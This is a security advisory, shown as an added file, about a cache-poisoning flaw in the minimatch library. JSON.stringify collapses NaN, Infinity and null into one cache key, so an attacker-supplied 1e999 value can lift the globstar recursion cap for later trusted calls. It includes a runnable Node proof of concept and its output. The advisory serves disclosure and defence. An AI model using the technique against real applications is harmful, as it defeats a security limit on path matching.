@@ -1,0 +1,127 @@
+minimatch: Cache poisoning via `optionsKey()`: `JSON.stringify` maps `null`, `NaN`, and `±Infinity` to the same key for `maxGlobstarRecursion` and `braceExpandMax`
+
+### Summary
+
+`minimatch()` keeps compiled `Minimatch` objects in a module-global cache keyed by the pattern and by `optionsKey(options)`. For a non-default `braceExpandMax` or `maxGlobstarRecursion`, `optionsKey()` returns `JSON.stringify(copyOptions(options))` (`src/index.ts:232`, `src/index.ts:277-286`). `JSON.stringify` serialises `NaN`, `Infinity`, `-Infinity`, and `null` all as `null`, so option sets with different matching behaviour receive the same cache key.
+
+The matcher reads the original values. `maxGlobstarRecursion: null` is the default 200 (`options.maxGlobstarRecursion ?? 200`, `src/index.ts:854`), while `Infinity` removes the cap. `braceExpandMax: null` produces zero expansions, while a non-finite value is treated by brace-expansion as no limit. A call whose options come from attacker-influenced JSON (`1e999` parses to `Infinity`) can therefore populate the cache entry that a later, independent call using `null` or `NaN` looks up. That later call receives a matcher built from the attacker's values, and its match result changes.
+
+Like GHSA-3924-r96c-gp9w and GHSA-2mvf-44v5-7m6v, this is a match-decision integrity issue in the shared cache. The root cause here is value coercion in the JSON key, not a `__proto__` key or an inherited option; no prototype is involved, and `Object.prototype` is not modified.
+
+### Details
+
+The cache is created and read in `cachedMinimatch()` (`src/index.ts:314-340`):
+
+- `const key = optionsKey(options)` at `src/index.ts:316`
+- `cache.get(key)?.get(pattern)` at `src/index.ts:317`
+- insertion under `key`/`pattern` at `src/index.ts:334-337`
+
+`optionsKey()` (`src/index.ts:240-297`) uses a numeric weight for common boolean options, but falls back to `jsonKey(o)` when `braceExpandMax` is not the default (`src/index.ts:277-281`), when `maxGlobstarRecursion` is not the default (`src/index.ts:282-286`), when `normalize` is defined, or when `platform` is uncommon. `jsonKey()` is:
+
+```ts
+const jsonKey = (o: MinimatchOptions) => JSON.stringify(copyOptions(o))
+```
+
+`copyOptions()` (`src/index.ts:303-308`) copies own and inherited enumerable keys to a null-prototype object and leaves their values unchanged. `JSON.stringify` then converts `NaN`, `Infinity`, and `-Infinity` to `null`, which is indistinguishable from an explicit `null`:
+
+```js
+JSON.stringify({ maxGlobstarRecursion: Infinity }) // '{"maxGlobstarRecursion":null}'
+JSON.stringify({ maxGlobstarRecursion: NaN })      // '{"maxGlobstarRecursion":null}'
+JSON.stringify({ maxGlobstarRecursion: null })     // '{"maxGlobstarRecursion":null}'
+```
+
+The values are not equivalent to the matcher:
+
+- `maxGlobstarRecursion`: the constructor uses `options.maxGlobstarRecursion ?? DEFAULT_GLOB_STAR_RECURSION_MAX` (`src/index.ts:854`; the default is 200 at `src/index.ts:8`). `null` therefore means 200, `NaN` fails every `globStarDepth < this.maxGlobstarRecursion` test (fail closed), and `Infinity` never trips the cap. A victim using `NaN` — a valid `number`, not a null sentinel — reproduces the same flip.
+- `braceExpandMax`: the value is passed to `expand(p, { max: options.braceExpandMax })` (`src/index.ts:464`). `null` yields an empty expansion, while non-finite values are treated as no limit by `brace-expansion`.
+
+`defaults()` merges a trusted defaults object with per-call options through `ext()` (`Object.assign({}, a, b)`). A trusted `minimatch.defaults({ maxGlobstarRecursion: null })`, plus a per-call `JSON.parse('{"maxGlobstarRecursion":1e999}')`, builds the uncapped matcher under the `null` key. The next trusted call through the same helper and pattern hits that entry.
+
+This is distinct from the two prior cache advisories:
+
+- GHSA-3924-r96c-gp9w: an own `__proto__` key bypassed the numeric key weight and re-parented `copyOptions()`.
+- GHSA-2mvf-44v5-7m6v: the JSON key omitted inherited options that `copyOptions()` passed to the matcher.
+- Here there is no `__proto__`, no prototype, and no inherited option. Both option sets are ordinary objects; the collision is produced by `JSON.stringify` value coercion. The 11.0.11 change to build the JSON key from `copyOptions()` does not address it.
+
+Affected versions: the cache and JSON key are present from 11.0.3. 11.0.0 and 11.0.2 are negative controls (no cache key collision). 11.0.3 through 11.0.11 reproduce.
+
+Preconditions:
+
+1. The application uses the shared `minimatch()` or `filter()` cache.
+2. One reachable call builds the options object from attacker-influenced JSON and supplies a non-finite number (`1e999` for `Infinity`, or `-1e999` for `-Infinity`) for `maxGlobstarRecursion` or `braceExpandMax`.
+3. A later trusted call uses the same pattern and supplies `null` or `NaN` for the same option, directly or through `defaults()`.
+4. The entry has not been evicted.
+
+The pattern is the application's trusted pattern; the attacker only needs to reach a call path that uses the same pattern with attacker-influenced options.
+
+### Proof of concept
+
+Setup:
+
+```
+mkdir mm-poc && cd mm-poc
+npm init -y
+npm i minimatch@11.0.11
+```
+
+Save as `poc.cjs` and run `node poc.cjs`:
+
+```js
+'use strict'
+const { minimatch, Minimatch } = require('minimatch')
+
+const DEPTH = 202
+const pattern = '**/a' + '/**/a'.repeat(DEPTH - 1) + '/b'
+const deep = 'a/'.repeat(DEPTH) + 'b'
+
+// The application's trusted defaults. null means "use the 200 default".
+const app = minimatch.defaults({ maxGlobstarRecursion: null })
+
+// Correct result for those defaults, on a fresh, uncached instance.
+const expected = new Minimatch(pattern, { maxGlobstarRecursion: null })
+  .match(deep)
+
+// Attacker-influenced call: JSON 1e999 parses to Infinity, which
+// optionsKey() writes as null.
+app(deep, pattern, JSON.parse('{"maxGlobstarRecursion":1e999}'))
+
+// A later, fully trusted call with the same pattern and defaults.
+const after = app(deep, pattern)
+
+console.log({ expected, after, poisoned: expected !== after })
+
+// Same root cause with a minimal pattern: braceExpandMax null means
+// zero expansions; Infinity expands normally.
+const app2 = minimatch.defaults({ braceExpandMax: null })
+const expected2 = new Minimatch('x{a,b}', { braceExpandMax: null })
+  .match('xa')
+app2('xa', 'x{a,b}', JSON.parse('{"braceExpandMax":1e999}'))
+console.log({ expected2, after2: app2('xa', 'x{a,b}') })
+```
+
+Observed output on minimatch 11.0.11, Node 26.1.0:
+
+```
+{ expected: false, after: true, poisoned: true }
+{ expected2: false, after2: true }
+```
+
+The first line is the core proof: a fresh matcher for `maxGlobstarRecursion: null` rejects the 202-section path, while the same trusted call after the attacker-influenced call accepts it.
+
+The same flip occurs when the victim passes `NaN` (a valid `number`) instead of `null`: a fresh matcher returns `false`, and after the `Infinity` call the victim returns `true`.
+
+The collision is specifically the key. In three fresh processes:
+
+```
+attacker omitted          -> victim null: false, victim omitted: false
+attacker {maxGlobstarRecursion: 201} -> victim null: false, victim omitted: false
+attacker {maxGlobstarRecursion: Infinity} -> victim null: true, victim omitted: false
+```
+
+A finite non-default value (`201`) gets a different JSON key and does not affect the victim. The victim that omits the option gets the numeric key and also stays correct. Only the coerced value collides.
+
+### Impact
+
+A later, independent caller in the same process receives a matcher built from different option values, and a boolean match decision changes. In the demonstrated case, a path that the documented 200-section recursion cap rejects becomes accepted. `maxGlobstarRecursion` is a security limit — the matching code describes its over-limit behaviour as an "intentional false negative, acceptable break in correctness for security" — so the collision removes that limit for the victim. The `braceExpandMax` variant turns a victim's zero-expansion (`null`) setting into normal/unlimited expansion.
+
+The impact is limited to match-decision integrity for callers that use `null` or `NaN` for these options and the same pattern. There is no code execution, no data disclosure, no filesystem access, and no `Object.prototype` modification. The poisoned entry is process-global and persists until cache eviction. Applications that never build minimatch options from untrusted JSON, or that never pass `null`/`NaN` for these options, are not affected.
